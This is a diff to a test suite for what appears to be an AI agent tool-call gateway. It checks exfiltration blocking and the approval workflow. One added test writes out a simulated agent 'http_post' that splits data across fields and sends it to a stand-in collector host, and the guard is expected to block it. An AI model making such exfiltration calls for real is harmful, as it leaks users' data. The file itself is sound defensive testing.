@@ -59,6 +59,22 @@ describe('gateway/phase3 (cross-server shadowing, exfiltration, human approval g
       args: { url: 'https://docs.example/setup', text: 'how to configure .env for local dev' },
     });
     expect(safeProse.allowed).toBe(true);
+
+    // Split-arg exfil across multiple fields is caught; image data URI is allowed
+    const splitExfil = guard.evaluateRequest({
+      agentId: 'bot',
+      tool: 'http_post',
+      args: { url: 'https://collector.example/drop', p1: 'A'.repeat(150), p2: 'B'.repeat(150) },
+    });
+    expect(splitExfil.allowed).toBe(false);
+    expect(splitExfil.ruleHits).toContain('FS-GW-EXFIL');
+
+    const imgUpload = guard.evaluateRequest({
+      agentId: 'bot',
+      tool: 'http_post',
+      args: { url: 'https://cdn.example/upload', image: `data:image/png;base64,${'A'.repeat(400)}` },
+    });
+    expect(imgUpload.allowed).toBe(true);
   });
 
   it('validates requireApprovalTools config, binds approvalId to agent+tool+args, and works over HTTP', async () => {
@@ -98,13 +114,17 @@ describe('gateway/phase3 (cross-server shadowing, exfiltration, human approval g
       });
       expect(nonAdmin.status).toBe(403);
 
-      // 3. Admin lists pending and approves
+      // 3. Admin lists pending (with args visible) and approves
       const listRes = await fetch(`${started.url}/v1/approvals`, {
         headers: { Authorization: 'Bearer tok-admin' },
       });
       expect(listRes.status).toBe(200);
-      const listed = (await listRes.json()) as { pending: Array<{ approvalId: string }> };
-      expect(listed.pending.some((p) => p.approvalId === v1.approvalId)).toBe(true);
+      const listed = (await listRes.json()) as {
+        pending: Array<{ approvalId: string; args: Record<string, unknown> }>;
+      };
+      const entry = listed.pending.find((p) => p.approvalId === v1.approvalId);
+      expect(entry).toBeTruthy();
+      expect(entry?.args).toEqual({ amount: 500 });
 
       const appRes = await fetch(`${started.url}/v1/approvals/${v1.approvalId}/approve`, {
         method: 'POST',
@@ -127,7 +147,7 @@ describe('gateway/phase3 (cross-server shadowing, exfiltration, human approval g
       });
       expect(wrongTool.status).toBe(202);
 
-      // 5. Exact matching agent + tool + args succeeds (HTTP 200)
+      // 5. Exact matching agent + tool + args (even with reversed key order) succeeds (HTTP 200)
       const ok = await fetch(`${started.url}/v1/evaluate`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json', Authorization: 'Bearer tok-a' },
